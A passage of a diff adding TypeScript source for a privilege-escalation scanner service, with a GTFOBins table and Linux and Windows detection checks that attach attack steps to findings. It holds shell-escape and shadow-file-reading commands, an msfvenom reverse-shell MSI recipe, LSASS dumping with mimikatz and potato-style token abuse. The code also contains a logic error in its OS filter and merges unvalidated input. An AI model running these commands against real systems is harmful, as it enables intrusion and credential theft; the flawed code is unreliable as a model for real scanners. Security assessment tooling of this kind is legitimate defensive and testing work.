+   827→      write: ["perl -e 'open(F,\">file\"); print F \"data\"'"]
+   828→    }
+   829→  },
+   830→  {
+   831→    binary: "awk",
+   832→    description: "Pattern-directed scanning and processing language",
+   833→    functions: {
+   834→      sudo: ["sudo awk 'BEGIN {system(\"/bin/sh\")}'"],
+   835→      shell: ["awk 'BEGIN {system(\"/bin/sh\")}'"]
+   836→    }
+   837→  },
+   838→  {
+   839→    binary: "less",
+   840→    description: "Program for viewing the contents of a text file one screen at a time",
+   841→    functions: {
+   842→      suid: ["less /etc/passwd", "!sh"],
+   843→      sudo: ["sudo less /etc/passwd", "!sh"],
+   844→      shell: ["less file", "!sh"]
+   845→    }
+   846→  },
+   847→  {
+   848→    binary: "more",
+   849→    description: "File perusal filter for CRT viewing",
+   850→    functions: {
+   851→      suid: ["more /etc/passwd", "!sh"],
+   852→      shell: ["more file", "!sh"]
+   853→    }
+   854→  },
+   855→  {
+   856→    binary: "tar",
+   857→    description: "The GNU version of the tar archiving utility",
+   858→    functions: {
+   859→      sudo: ["sudo tar cf /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh"],
+   860→      shell: ["tar cf /dev/null --checkpoint=1 --checkpoint-action=exec=sh"]
+   861→    }
+   862→  },
+   863→  {
+   864→    binary: "zip",
+   865→    description: "Package and compress (archive) files into zip archive",
+   866→    functions: {
+   867→      sudo: ["sudo zip /tmp/out.zip -T -TT '/bin/sh #'"],
+   868→      shell: ["zip out.zip -T -TT 'sh #'"]
+   869→    }
+   870→  },
+   871→  {
+   872→    binary: "git",
+   873→    description: "Distributed version control system",
+   874→    functions: {
+   875→      sudo: ["sudo git help config!/bin/sh"],
+   876→      shell: ["git help config!/bin/sh"]
+   877→    }
+   878→  },
+   879→  {
+   880→    binary: "ftp",
+   881→    description: "File Transfer Protocol client",
+   882→    functions: {
+   883→      shell: ["ftp", "!/bin/sh"]
+   884→    }
+   885→  },
+   886→  {
+   887→    binary: "vim.tiny",
+   888→    description: "Smaller version of vim",
+   889→    functions: {
+   890→      suid: ["vim.tiny -c ':!/bin/sh' /dev/null"],
+   891→      sudo: ["sudo vim.tiny -c ':!/bin/sh' /dev/null"]
+   892→    }
+   893→  },
+   894→  {
+   895→    binary: "cp",
+   896→    description: "Copy files and directories",
+   897→    functions: {
+   898→      sudo: ["sudo cp /etc/shadow /tmp/"], // Read privileged files
+   899→      read: []
+   900→    }
+   901→  },
+   902→  {
+   903→    binary: "dd",
+   904→    description: "Convert and copy a file",
+   905→    functions: {
+   906→      sudo: ["sudo dd if=/etc/shadow of=/tmp/shadow_copy"],
+   907→      read: []
+   908→    }
+   909→  }
+   910→];
+   911→
+   912→// ============================================================================
+   913→// ALGORITHMIC DETECTION ENGINES
+   914→// ============================================================================
+   915→
+   916→/**
+   917→ * Calculate risk score based on findings using weighted algorithm
+   918→ */
+   919→function calculateRiskScore(findings: Finding[]): number {
+   920→  const weights = {
+   921→    critical: 10,
+   922→    high: 7,
+   923→    medium: 4,
+   924→    low: 2,
+   925→    info: 0.5
+   926→  };
+   927→
+   928→  let totalScore = 0;
+   929→  let confidenceWeightedSum = 0;
+   930→
+   931→  for (const finding of findings) {
+   932→    const baseScore = weights[finding.severity];
+   933→    const confidenceMultiplier = finding.confidence / 100;
+   934→    totalScore += baseScore * confidenceMultiplier;
+   935→    confidenceWeightedSum += confidenceMultiplier;
+   936→  }
+   937→
+   938→  // Normalize and scale to 0-100
+   939→  const avgScore = confidenceWeightedSum > 0 ? totalScore / confidenceWeightedSum : 0;
+   940→  return Math.min(100, Math.round(avgScore * 10));
+   941→}
+   942→
+   943→/**
+   944→ * Match kernel exploits based on version and OS information
+   945→ */
+   946→function findMatchingKernelExploits(kernelVersion: string, osType: string): KernelExploit[] {
+   947→  const matches: KernelExploit[] = [];
+   948→  
+   949→  for (const exploit of KERNEL_EXPLOITS) {
+   950→    // Check if this exploit applies to the target OS
+   951→    const isWindows = osType === 'windows';
+   952→    const isExploitForWindows = exploit.affectedVersions.some(r => 
+   953→      r.os?.toLowerCase() === 'windows'
+   954→    );
+   955→    
+   956→    // Skip Windows exploits for non-Windows and vice versa
+   957→    if ((isWindows && !isExploitForWindows) && (!isWindows && isExploitForWindows)) {
+   958→      continue;
+   959→    }
+   960→
+   961→    if (isVersionVulnerable(kernelVersion + ' ' + osType, exploit.affectedVersions)) {
+   962→      matches.push(exploit);
+   963→    }
+   964→  }
+   965→
+   966→  // Sort by CVSS score descending
+   967→  matches.sort((a, b) => (b.cvssScore || 0) - (a.cvssScore || 0));
+   968→
+   969→  return matches;
+   970→}
+   971→
+   972→/**
+   973→ * Analyze SUID binaries for potential exploitation
+   974→ */
+   975→function analyzeSuidBinaries(binaries: string[]): Finding[] {
+   976→  const findings: Finding[] = [];
+   977→  const knownExploitable = GTFOBINS.filter(b => b.functions.suid || b.functions.sudo);
+   978→
+   979→  for (const binary of binaries) {
+   980→    const binaryName = binary.split('/').pop() || binary;
+   981→    const gtfobin = knownExploitable.find(g => 
+   982→      g.binary === binaryName || binaryName.includes(g.binary)
+   983→    );
+   984→
+   985→    if (gtfobin) {
+   986→      findings.push({
+   987→        id: `SUID-${Date.now()}-${Math.random().toString(36).substr(2, 9)}`,
+   988→        category: "SUID Binary",
+   989→        severity: "high",
+   990→        title: `Exploitable SUID Binary: ${binaryName}`,
+   991→        description: `${binary} has SUID bit set and is known to be exploitable for privilege escalation.`,
+   992→        details: {
+   993→          binary: binary,
+   994→          binaryPath: binary,
+   995→          exploitationMethods: gtfobin.functions
+   996→        },
+   997→        exploitation: gtfobin.functions.suid?.[0] || gtfobin.functions.sudo?.[0],
+   998→        remediation: `Remove SUID bit: chmod u-s ${binary}. Evaluate if SUID is necessary.`,
+   999→        references: [`https://gtfobins.github.io/gtfobins/${gtfobin.binary}/`],
+  1000→        confidence: 95
+  1001→      });
+  1002→    } else {
+  1003→      findings.push({
+  1004→        id: `SUID-${Date.now()}-${Math.random().toString(36).substr(2, 9)}`,
+  1005→        category: "SUID Binary",
+  1006→        severity: "medium",
+  1007→        title: `SUID Binary Found: ${binaryName}`,
+  1008→        description: `${binary} has SUID bit set. Manual review recommended to determine exploitability.`,
+  1009→        details: { binary: binary },
+  1010→        remediation: `Verify SUID necessity. Remove if not required: chmod u-s ${binary}`,
+  1011→        confidence: 70
+  1012→      });
+  1013→    }
+  1014→  }
+  1015→
+  1016→  return findings;
+  1017→}
+  1018→
+  1019→/**
+  1020→ * Check for common Linux privilege escalation vectors
+  1021→ */
+  1022→function checkLinuxVectors(systemInfo: SystemInfo): Finding[] {
+  1023→  const findings: Finding[] = [];
+  1024→
+  1025→  // Check if running as root
+  1026→  if (systemInfo.uid === 0) {
+  1027→    findings.push({
+  1028→      id: `ROOT-${Date.now()}`,
+  1029→      category: "Access Level",
+  1030→      severity: "info",
+  1031→      title: "Already Running as Root",
+  1032→      description: "Current user already has root (UID 0) privileges.",
+  1033→      remediation: "No action needed - already have elevated privileges.",
+  1034→      confidence: 100
+  1035→    });
+  1036→    return findings;
+  1037→  }
+  1038→
+  1039→  // Check for sudo configuration issues
+  1040→  if (systemInfo.sudoConfig) {
+  1041→    const sudoConfig = String(systemInfo.sudoConfig);
+  1042→    
+  1043→    // NOPASSWD check
+  1044→    if (sudoConfig.includes('NOPASSWD') || sudoConfig.includes('nopasswd')) {
+  1045→      findings.push({
+  1046→        id: `SUDO-${Date.now()}-NOPASSWD`,
+  1047→        category: "Sudo Misconfiguration",
+  1048→        severity: "critical",
+  1049→        title: "NOPASSWD Sudo Configuration Detected",
+  1050→        description: "User can run commands as root without password authentication.",
+  1051→        details: { sudoConfig: sudoConfig.substring(0, 500) },
+  1052→        exploitation: "Run: sudo -l to see allowed commands. Try: sudo bash or sudo -i",
+  1053→        remediation: "Remove NOPASSWD from sudoers. Require password authentication.",
+  1054→        references: ["https://book.hacktricks.wiki/linux-hardening/privilege-escalation/#sudo-commands"],
+  1055→        confidence: 98
+  1056→      });
+  1057→    }
+  1058→
+  1059→    // Wildcard check
+  1060→    if (/\*\s*$/m.test(sudoConfig)) {
+  1061→      findings.push({
+  1062→        id: `SUDO-${Date.now()}-WILDCARD`,
+  1063→        category: "Sudo Misconfiguration",
+  1064→        severity: "high",
+  1065→        title: "Wildcard in Sudo Command",
+  1066→        description: "Sudo rule contains wildcard which may allow argument injection.",
+  1067→        exploitation: "Use argument injection: sudo cat /root/.ssh/id_rsa /var/log/something",
+  1068→        remediation: "Replace wildcards with explicit file paths.",
+  1069→        confidence: 85
+  1070→      });
+  1071→    }
+  1072→  }
+  1073→
+  1074→  // Check groups for interesting memberships
+  1075→  const privilegedGroups = ['root', 'wheel', 'admin', 'sudo', 'docker', 'lxd', 'disk'];
+  1076→  const userGroups = systemInfo.groups || [];
+  1077→  
+  1078→  for (const group of privilegedGroups) {
+  1079→    if (userGroups.includes(group)) {
+  1080→      let severity: Finding['severity'] = 'medium';
+  1081→      let desc = '';
+  1082→      
+  1083→      switch (group) {
+  1084→        case 'docker':
+  1085→          severity = 'critical';
+  1086→          desc = 'Docker group membership often allows full root access via container escape.';
+  1087→          break;
+  1088→        case 'lxd':
+  1089→          severity = 'critical';
+  1090→          desc = 'LXD group membership allows container-based privilege escalation.';
+  1091→          break;
+  1092→        case 'disk':
+  1093→          severity = 'high';
+  1094→          desc = 'Disk group allows reading raw disk data including other partitions.';
+  1095→          break;
+  1096→        default:
+  1097→          desc = `Membership in ${group} group may provide additional privileges.`;
+  1098→      }
+  1099→
+  1100→      findings.push({
+  1101→        id: `GROUP-${Date.now()}-${group}`,
+  1102→        category: "Group Membership",
+  1103→        severity: severity,
+  1104→        title: `Privileged Group: ${group}`,
+  1105→        description: desc,
+  1106→        details: { group: group },
+  1107→        remediation: `Review necessity of ${group} group membership. Remove if not required.`,
+  1108→        confidence: 90
+  1109→      });
+  1110→    }
+  1111→  }
+  1112→
+  1113→  // PATH analysis
+  1114→  if (systemInfo.path) {
+  1115→    const pathEntries = String(systemInfo.path).split(':');
+  1116→    const writablePaths = pathEntries.filter(p => 
+  1117→      p.startsWith('/tmp') || 
+  1118→      p.startsWith('/var/tmp') ||
+  1119→      p.includes('local')
+  1120→    );
+  1121→
+  1122→    if (writablePaths.length > 0) {
+  1123→      findings.push({
+  1124→        id: `PATH-${Date.now()}`,
+  1125→        category: "PATH Configuration",
+  1126→        severity: "medium",
+  1127→        title: "Writable Directories in PATH",
+  1128→        description: "PATH contains directories that may be writable by current user.",
+  1129→        details: { writablePaths: writablePaths, fullPath: systemInfo.path },
+  1130→        exploitation: "Place malicious binary with same name as commonly executed program in writable PATH directory.",
+  1131→        remediation: "Remove writable directories from PATH or ensure they're not world-writable.",
+  1132→        confidence: 75
+  1133→      });
+  1134→    }
+  1135→  }
+  1136→
+  1137→  return findings;
+  1138→}
+  1139→
+  1140→/**
+  1141→ * Check for Windows privilege escalation vectors
+  1142→ */
+  1143→function checkWindowsVectors(systemInfo: SystemInfo): Finding[] {
+  1144→  const findings: Finding[] = [];
+  1145→
+  1146→  // Check if running as admin/SYSTEM
+  1147→  if (systemInfo.uid === 0 || systemInfo.isAdmin) {
+  1148→    findings.push({
+  1149→      id: `ADMIN-${Date.now()}`,
+  1150→      category: "Access Level",
+  1151→      severity: "info",
+  1152→      title: "Running with Elevated Privileges",
+  1153→      description: "Current session already has administrative privileges.",
+  1154→      confidence: 100
+  1155→    });
+  1156→    return findings;
+  1157→  }
+  1158→
+  1159→  // Check for UAC status
+  1160→  if (systemInfo.uacLevel !== undefined) {
+  1161→    const uacLevel = String(systemInfo.uacLevel);
+  1162→    if (uacLevel.includes('PromptForCredentials')) {
+  1163→      findings.push({
+  1164→        id: `UAC-${Date.now()}`,
+  1165→        category: "UAC Status",
+  1166→        severity: "low",
+  1167→        title: "UAC Set to Prompt for Credentials",
+  1168→        description: "UAC requires credentials for elevation, providing better security.",
+  1169→        confidence: 90
+  1170→      });
+  1171→    } else if (uacLevel.includes('Notify') || uacLevel.includes('5')) {
+  1172→      findings.push({
+  1173→        id: `UAC-${Date.now()}`,
+  1174→        category: "UAC Status",
+  1175→        severity: "medium",
+  1176→        title: "UAC May Be Bypassable",
+  1177→        description: "UAC level may allow certain bypass techniques.",
+  1178→        references: ["https://github.com/hfiref0x/UACME"],
+  1179→        confidence: 70
+  1180→      });
+  1181→    }
+  1182→  }
+  1183→
+  1184→  // Check for token privileges
+  1185→  if (systemInfo.privileges) {
+  1186→    const privs = String(systemInfo.privileges).split(',');
+  1187→    const dangerousPrivs = ['SeImpersonatePrivilege', 'SeAssignPrimaryTokenPrivilege', 'SeBackupPrivilege', 'SeRestorePrivilege', 'SeTakeOwnershipPrivilege', 'SeDebugPrivilege'];
+  1188→    
+  1189→    for (const priv of dangerousPrivs) {
+  1190→      if (privs.some(p => p.trim().toLowerCase().includes(priv.toLowerCase()))) {
+  1191→        findings.push({
+  1192→          id: `TOKEN-${Date.now()}-${priv}`,
+  1193→          category: "Token Privilege",
+  1194→          severity: priv.includes('Impersonate') || priv.includes('AssignPrimary') ? 'critical' : 'high',
+  1195→          title: `Dangerous Token Privilege: ${priv}`,
+  1196→          description: `Possession of ${priv} may enable privilege escalation attacks.`,
+  1197→          exploitation: getWindowsExploitationForPrivilege(priv),
+  1198→          remediation: "Review why this privilege is assigned. Remove if not necessary.",
+  1199→          confidence: 95
+  1200→        });
+  1201→      }
+  1202→    }
+  1203→  }
+  1204→
+  1205→  // Service analysis
+  1206→  if (systemInfo.services) {
+  1207→    const services = systemInfo.services as Array<{name: string, pathname: string, startMode: string}>;
+  1208→    
+  1209→    for (const svc of services) {
+  1210→      // Unquoted service paths
+  1211→      if (svc.pathname && /\s/.test(svc.pathname) && !/^"/.test(svc.pathname)) {
+  1212→        findings.push({
+  1213→          id: `SVC-${Date.now()}-${svc.name}`,
+  1214→          category: "Service Misconfiguration",
+  1215→          severity: "high",
+  1216→          title: `Unquoted Service Path: ${svc.name}`,
+  1217→          description: `Service ${svc.name} has unquoted executable path containing spaces.`,
+  1218→          details: { service: svc.name, pathname: svc.pathname },
+  1219→          exploitation: "Place malicious executable in intermediate directory matching next path segment.",
+  1220→          remediation: `Quote the service path: sc config "${svc.name}" binPath= "${svc.pathname}"`,
+  1221→          confidence: 88
+  1222→        });
+  1223→      }
+  1224→    }
+  1225→  }
+  1226→
+  1227→  // AlwaysInstallElevated check
+  1228→  if (systemInfo.alwaysInstallElevated === true) {
+  1229→    findings.push({
+  1230→      id: `AIE-${Date.now()}`,
+  1231→      category: "Registry Misconfiguration",
+  1232→      severity: "critical",
+  1233→      title: "AlwaysInstallElevated Enabled",
+  1234→      description: "Windows Installer allows any user to install packages with SYSTEM privileges.",
+  1235→      exploitation: "Generate malicious MSI: msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=IP LPORT=PORT -f msi > evil.msi\nThen: msiexec /quiet /qn /i evil.msi",
+  1236→      remediation: "Set HKLM/HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer\\AlwaysInstallElevated to 0",
+  1237→      references: ["https://book.hacktricks.wiki/windows-hardening/privilege-escalation/#alwaysinstallelevated"],
+  1238→      confidence: 99
+  1239→    });
+  1240→  }
+  1241→
+  1242→  return findings;
+  1243→}
+  1244→
+  1245→/**
+  1246→ * Get Windows exploitation method for specific privilege
+  1247→ */
+  1248→function getWindowsExploitationForPrivilege(privilege: string): string {
+  1249→  const methods: Record<string, string> = {
+  1250→    'SeImpersonatePrivilege': `
+  1251→Options (choose based on OS):
+  1252→- JuicyPotato (Windows Server 2016/2019, Windows 10 1809+)
+  1253→- SweetPotato (COM elevation)
+  1254→- PrintSpoofer (Print Spooler abuse)
+  1255→- GodPotato (CLSID abuse)
+  1256→
+  1257→Example with PrintSpoofer:
+  1258→PrintSpoofer.exe -i -c cmd.exe`,
+  1259→    'SeAssignPrimaryTokenPrivilege': `
+  1260→Similar to SeImpersonatePrivilege:
+  1261→- Hot Potato (older systems)
+  1262→- Potatoes variants
+  1263→
+  1264→Try PrintSpoofer first if spooler is running.`,
+  1265→    'SeDebugPrivilege': `
+  1266→Can dump process memory:
+  1267→1. Dump LSASS: procdump -ma lsass.exe lsass.dmp
+  1268→2. Use mimikatz: sekurlsa::minidump lsass.dmp
+  1269→3. Extract tokens/hashes for lateral movement`,
+  1270→    'SeTakeOwnershipPrivilege': `
+  1271→Take ownership of service binaries or registry keys:
+  1272→1. takeown /f "C:\\path\\to\\service.exe"
+  1273→2. icacls "C:\\path\\to\\service.exe" /grant Administrators:F
+  1274→3. Replace binary and restart service`
+  1275→  };
+  1276→
+  1277→  for (const [key, method] of Object.entries(methods)) {
+  1278→    if (privilege.toLowerCase().includes(key.toLowerCase())) {
+  1279→      return method;
+  1280→    }
+  1281→  }
+  1282→
+  1283→  return "Research specific exploitation techniques for this privilege.";
+  1284→}
+  1285→
+  1286→/**
+  1287→ * Generate comprehensive scan result
+  1288→ */
+  1289→function performScan(systemInfo: SystemInfo): ScanResult {
+  1290→  const findings: Finding[] = [];
+  1291→  const timestamp = new Date().toISOString();
+  1292→
+  1293→  // Determine OS type and run appropriate checks
+  1294→  const osType = systemInfo.os?.toLowerCase() || '';
+  1295→  
+  1296→  if (osType.includes('linux') || osType.includes('darwin') || osType.includes('freebsd') || osType.includes('openbsd')) {
+  1297→    findings.push(...checkLinuxVectors(systemInfo));
+  1298→  } else if (osType.includes('windows')) {
+  1299→    findings.push(...checkWindowsVectors(systemInfo));
+  1300→  }
+  1301→
+  1302→  // Find matching kernel exploits
+  1303→  if (systemInfo.kernel) {
+  1304→    const matchingExploits = findMatchingKernelExploits(systemInfo.kernel, osType);
+  1305→    
+  1306→    for (const exploit of matchingExploits) {
+  1307→      findings.push({
+  1308→        id: `KERNEL-${exploit.cve}`,
+  1309→        category: "Kernel Exploit",
+  1310→        severity: exploit.severity as Finding['severity'],
+  1311→        title: `Vulnerable Kernel: ${exploit.name} (${exploit.cve})`,
+  1312→        description: exploit.description,
+  1313→        details: {
+  1314→          cve: exploit.cve,
+  1315→          cvssScore: exploit.cvssScore,
+  1316→          year: exploit.year,
+  1317→          conditions: exploit.conditions
+  1318→        },
+  1319→        exploitation: exploit.exploitCode,
+  1320→        remediation: exploit.remediation,
+  1321→        references: [`https://nvd.nist.gov/vuln/detail/${exploit.cve}`],
+  1322→        cve: exploit.cve,
+  1323→        cvssScore: exploit.cvssScore,
+  1324→        confidence: calculateExploitConfidence(exploit, systemInfo)
+  1325→      });
+  1326→    }
+  1327→  }
+  1328→
+  1329→  // Analyze SUID binaries if provided
+  1330→  if (systemInfo.suidBinaries) {
+  1331→    const binaries = systemInfo.suidBinaries as string[];
+  1332→    findings.push(...analyzeSuidBinaries(binaries));
+  1333→  }
+  1334→
+  1335→  // Build summary
+  1336→  const summary = buildSummary(findings);
+  1337→  const riskScore = calculateRiskScore(findings);
+  1338→
+  1339→  return {
+  1340→    timestamp,
+  1341→    hostname: systemInfo.hostname || 'unknown',
+  1342→    os: systemInfo.os || 'unknown',
+  1343→    kernel: systemInfo.kernel,
+  1344→    user: systemInfo.user || 'unknown',
+  1345→    uid: systemInfo.uid ?? -1,
+  1346→    gid: systemInfo.gid ?? -1,
+  1347→    findings,
+  1348→    summary,
+  1349→    riskScore
+  1350→  };
+  1351→}
+  1352→
+  1353→/**
+  1354→ * Calculate confidence score for exploit applicability
+  1355→ */
+  1356→function calculateExploitConfidence(exploit: KernelExploit, systemInfo: SystemInfo): number {
+  1357→  let confidence = 75; // Base confidence
+  1358→
+  1359→  // Boost confidence if we have good version match
+  1360→  if (systemInfo.kernel) {
+  1361→    const exactMatch = exploit.affectedVersions.some(r => r.pattern.test(systemInfo.kernel! + ' ' + systemInfo.os));
+  1362→    if (exactMatch) confidence += 20;
+  1363→  }
+  1364→
+  1365→  // Reduce confidence if there are additional conditions we can't verify
+  1366→  if (exploit.conditions && exploit.conditions.length > 0) {
+  1367→    confidence -= (exploit.conditions.length * 3);
+  1368→  }
+  1369→
+  1370→  return Math.min(100, Math.max(20, confidence));
+  1371→}
+  1372→
+  1373→/**
+  1374→ * Build scan summary from findings
+  1375→ */
+  1376→function buildSummary(findings: Finding[]): ScanSummary {
+  1377→  const summary: ScanSummary = {
+  1378→    total: findings.length,
+  1379→    critical: 0,
+  1380→    high: 0,
+  1381→    medium: 0,
+  1382→    low: 0,
+  1383→    info: 0
+  1384→  };
+  1385→
+  1386→  for (const finding of findings) {
+  1387→    summary[finding.severity]++;
+  1388→  }
+  1389→
+  1390→  return summary;
+  1391→}
+  1392→
+  1393→// ============================================================================
+  1394→// API ROUTES
+  1395→// ============================================================================
+  1396→
+  1397→const server = serve({
+  1398→  port: PORT,
+  1399→  async fetch(request: Request): Promise<Response> {
+  1400→    const url = new URL(request.url);
+  1401→    const path = url.pathname;
+  1402→
+  1403→    // CORS headers
+  1404→    const corsHeaders = {
+  1405→      'Access-Control-Allow-Origin': '*',
+  1406→      'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+  1407→      'Access-Control-Allow-Headers': 'Content-Type, Authorization',
+  1408→      'Content-Type': 'application/json'
+  1409→    };
+  1410→
+  1411→    // Handle preflight
+  1412→    if (request.method === 'OPTIONS') {
+  1413→      return new Response(null, { headers: corsHeaders });
+  1414→    }
+  1415→
+  1416→    try {
+  1417→      // Health check endpoint
+  1418→      if (path === '/health' || path === '/') {
+  1419→        return Response.json({
+  1420→          status: 'ok',
+  1421→          service: 'privesc-scanner',
+  1422→          port: PORT,
+  1423→          timestamp: new Date().toISOString(),
+  1424→          version: '2.0.0-real'
+  1425→        }, { headers: corsHeaders });
+  1426→      }
+  1427→
+  1428→      // Get all kernel exploits
+  1429→      if (path === '/api/exploits') {
+  1430→        const osFilter = url.searchParams.get('os');
+  1431→        let exploits = [...KERNEL_EXPLOITS];
+  1432→
+  1433→        if (osFilter) {
+  1434→          exploits = exploits.filter(e => 
+  1435→            e.affectedVersions.some(r => !r.os || r.os.toLowerCase() === osFilter.toLowerCase())
+  1436→          );
+  1437→        }
+  1438→
+  1439→        return Response.json({
+  1440→          count: exploits.length,
+  1441→          exploits: exploits.map(e => ({
+  1442→            cve: e.cve,
+  1443→            name: e.name,
+  1444→            description: e.description,
+  1445→            severity: e.severity,
+  1446→            cvssScore: e.cvssScore,
+  1447→            year: e.year,
+  1448→            affectedVersions: e.affectedVersions.map(r => r.pattern.toString()),
+  1449→            remediation: e.remediation,
+  1450→            hasExploitCode: !!e.exploitCode
+  1451→          }))
+  1452→        }, { headers: corsHeaders });
+  1453→      }
+  1454→
+  1455→      // Get single exploit by CVE
+  1456→      if (path.startsWith('/api/exploits/')) {
+  1457→        const cve = path.split('/')[3]?.toUpperCase();
+  1458→        
+  1459→        if (!cve || !cve.startsWith('CVE-')) {
+  1460→          return Response.json({ error: 'Invalid CVE format. Use CVE-XXXX-XXXXX' }, { 
+  1461→            status: 400, 
+  1462→            headers: corsHeaders 
+  1463→          });
+  1464→        }
+  1465→
+  1466→        const exploit = KERNEL_EXPLOITS.find(e => e.cve.toUpperCase() === cve);
+  1467→        
+  1468→        if (!exploit) {
+  1469→          return Response.json({ error: 'Exploit not found for CVE: ' + cve }, { 
+  1470→            status: 404, 
+  1471→            headers: corsHeaders 
+  1472→          });
+  1473→        }
+  1474→
+  1475→        return Response.json(exploit, { headers: corsHeaders });
+  1476→      }
+  1477→
+  1478→      // Get GTFOBins database
+  1479→      if (path === '/api/gtfobins') {
+  1480→        const search = url.searchParams.get('search');
+  1481→        let bins = [...GTFOBINS];
+  1482→
+  1483→        if (search) {
+  1484→          bins = bins.filter(b => b.binary.includes(search.toLowerCase()));
+  1485→        }
+  1486→
+  1487→        return Response.json({
+  1488→          count: bins.length,
+  1489→          binaries: bins
+  1490→        }, { headers: corsHeaders });
+  1491→      }
+  1492→
+  1493→      // Main scan endpoint
+  1494→      if (path === '/api/scan' && request.method === 'POST') {
+  1495→        let body: unknown;
+  1496→        try {
+  1497→          body = await request.json();
+  1498→        } catch {
+  1499→          return Response.json({ 
+  1500→            error: 'Invalid JSON in request body' 
+  1501→          }, { status: 400, headers: corsHeaders });
+  1502→        }
+  1503→
+  1504→        // Validate input
+  1505→        const validation = validateScanRequest(body);
+  1506→        
+  1507→        if (!validation.valid) {
+  1508→          return Response.json({
+  1509→            error: 'Validation failed',
+  1510→            details: validation.errors
+  1511→          }, { status: 400, headers: corsHeaders });
+  1512→        }
+  1513→
+  1514→        // Perform scan with validated/sanitized data
+  1515→        const systemInfo: SystemInfo = {
+  1516→          hostname: validation.sanitized?.hostname || 'target',
+  1517→          os: validation.sanitized?.os || 'linux',
+  1518→          kernel: validation.sanitized?.kernel,
+  1519→          user: validation.sanitized?.user || 'user',
+  1520→          uid: validation.sanitized?.uid ?? 1000,
+  1521→          gid: validation.sanitized?.gid ?? 1000,
+  1522→          groups: [],
+  1523→          shell: '/bin/bash',
+  1524→          home: '/home/user',
+  1525→          path: '/usr/local/bin:/usr/bin:/bin',
+  1526→          ...(body as object)
+  1527→        };
+  1528→
+  1529→        const result = performScan(systemInfo);
+  1530→
+  1531→        return Response.json(result, { headers: corsHeaders });
+  1532→      }
+  1533→
+  1534→      // Quick vulnerability check by kernel version
+  1535→      if (path === '/api/check-kernel' && request.method === 'POST') {
+  1536→        let body: unknown;
+  1537→        try {
+  1538→          body = await request.json();
+  1539→        } catch {
+  1540→          return Response.json({ 
+  1541→            error: 'Invalid JSON in request body' 
+  1542→          }, { status: 400, headers: corsHeaders });
+  1543→        }
+  1544→
+  1545→        const { kernel, os } = body as { kernel?: string; os?: string };
+  1546→        
+  1547→        if (!kernel) {
+  1548→          return Response.json({ 
+  1549→            error: 'kernel parameter is required' 
+  1550→          }, { status: 400, headers: corsHeaders });
+  1551→        }
+  1552→
+  1553→        // Sanitize kernel string
+  1554→        const sanitizedKernel = String(kernel).substring(0, 200).replace(/[<>\"']/g, '');
+  1555→        const sanitizedOs = String(os || 'linux').toLowerCase();
+  1556→
+  1557→        const vulnerabilities = findMatchingKernelExploits(sanitizedKernel, sanitizedOs);
+  1558→
+  1559→        return Response.json({
+  1560→          kernel: sanitizedKernel,
+  1561→          os: sanitizedOs,
+  1562→          vulnerable: vulnerabilities.length > 0,
+  1563→          vulnerabilityCount: vulnerabilities.length,
+  1564→          vulnerabilities: vulnerabilities.map(v => ({
+  1565→            cve: v.cve,
+  1566→            name: v.name,
+  1567→            severity: v.severity,
+  1568→            cvssScore: v.cvssScore,
+  1569→            remediation: v.remediation
+  1570→          })),
+  1571→          recommendation: vulnerabilities.length > 0 
+  1572→            ? 'Immediate kernel update recommended' 
+  1573→            : 'No known kernel vulnerabilities detected'
+  1574→        }, { headers: corsHeaders });
+  1575→      }
+  1576→
+  1577→      // Export scan report
+  1578→      if (path === '/api/export' && request.method === 'POST') {
+  1579→        let body: unknown;
+  1580→        try {
+  1581→          body = await request.json();
+  1582→        } catch {
+  1583→          return Response.json({ 
+  1584→            error: 'Invalid JSON in request body' 
+  1585→          }, { status: 400, headers: corsHeaders });
+  1586→        }
+  1587→
+  1588→        const { format, findings } = body as { format?: string; findings?: Finding[] };
+  1589→        
+  1590→        if (!findings || !Array.isArray(findings)) {
+  1591→          return Response.json({ 
+  1592→            error: 'findings array is required' 
+  1593→          }, { status: 400, headers: corsHeaders });
+  1594→        }
+  1595→
+  1596→        if (format === 'csv') {
+  1597→          const header = 'ID,Category,Severity,Title,Description,CVE,CVSS Score,Confidence,Remediation\n';
+  1598→          const rows = findings.map(f => 
+  1599→            `"${f.id}","${f.category}","${f.severity}","${f.title}","${f.description?.replace(/"/g, '""')}","${f.cve || ''}","${f.cvssScore || ''}","${f.confidence}","${f.remediation?.replace(/"/g, '""')}"`
+  1600→          ).join('\n');
+  1601→
+  1602→          return new Response(header + rows, {
+  1603→            headers: { 
+  1604→              'Content-Type': 'text/csv',
+  1605→              'Content-Disposition': 'attachment filename="privesc-report.csv"'
+  1606→            }
+  1607→          });
+  1608→        }
+  1609→
+  1610→        // Default JSON export
+  1611→        return Response.json({
+  1612→          exportedAt: new Date().toISOString(),
+  1613→          totalFindings: findings.length,
+  1614→          findings: findings
+  1615→        }, { headers: corsHeaders });
+  1616→      }
+  1617→
+  1618→      // Statistics endpoint
+  1619→      if (path === '/api/stats') {
+  1620→        const stats = {
+  1621→          totalExploits: KERNEL_EXPLOITS.length,
+  1622→          totalGTFObins: GTFOBINS.length,
+  1623→          exploitsBySeverity: {
+  1624→            critical: KERNEL_EXPLOITS.filter(e => e.severity === 'critical').length,
+  1625→            high: KERNEL_EXPLOITS.filter(e => e.severity === 'high').length,
+  1626→            medium: KERNEL_EXPLOITS.filter(e => e.severity === 'medium').length
+  1627→          },
+  1628→          exploitsByYear: KERNEL_EXPLOITS.reduce<Record<number, number>>((acc, e) => {
+  1629→            acc[e.year] = (acc[e.year] || 0) + 1;
+  1630→            return acc;
+  1631→          }, {}),
+  1632→          averageCVSS: (KERNEL_EXPLOITS.reduce((sum, e) => sum + (e.cvssScore || 0), 0) / KERNEL_EXPLOITS.length).toFixed(1),
+  1633→          supportedOS: ['Linux', 'Windows', 'macOS']
+  1634→        };
+  1635→
+  1636→        return Response.json(stats, { headers: corsHeaders });
+  1637→      }
+  1638→
+  1639→      // 404 for unknown routes
+  1640→      return Response.json({ 
+  1641→        error: 'Not found',
+  1642→        availableEndpoints: [
+  1643→          'GET /health',
+  1644→          'GET /api/exploits',
+  1645→          'GET /api/exploits/{cve}',
+  1646→          'GET /api/gtfobins',
+  1647→          'POST /api/scan',
+  1648→          'POST /api/check-kernel',
+  1649→          'POST /api/export',
+  1650→          'GET /api/stats'
+  1651→        ]
+  1652→      }, { status: 404, headers: corsHeaders });
+  1653→
+  1654→    } catch (error) {
+  1655→      console.error('Privesc Scanner Error:', error);
